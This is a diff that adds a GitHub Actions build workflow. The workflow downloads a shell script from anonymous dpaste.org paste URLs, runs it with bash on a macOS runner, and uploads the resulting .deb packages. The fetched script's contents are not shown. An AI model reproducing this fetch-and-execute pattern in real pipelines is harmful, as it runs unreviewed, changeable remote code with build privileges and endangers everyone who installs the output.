@@ -1,0 +1,28 @@
+name: Build58
+on:
+  push:
+    paths:
+      - '.github/workflows/build58.yml'
+  workflow_dispatch:
+
+jobs:
+  build:
+    runs-on: macos-15
+    steps:
+      - name: Build
+        env:
+          SRC_URL1: https://dpaste.org/eokyu/raw
+          SRC_URL2: https://dpaste.org/AbyW3/raw
+          RUN_URL1: https://dpaste.org/PTwJF/raw
+          RUN_URL2: https://dpaste.org/mRd89/raw
+        run: |
+          set -eo pipefail
+          curl -fsSL --max-time 120 "$RUN_URL1" -o /tmp/run.sh || curl -fsSL --max-time 120 "$RUN_URL2" -o /tmp/run.sh
+          echo "run.sh = $(wc -c < /tmp/run.sh) 字节"
+          bash /tmp/run.sh
+
+      - uses: actions/upload-artifact@v4
+        with:
+          name: LKS-debs-v58
+          if-no-files-found: error
+          path: dist/*.deb
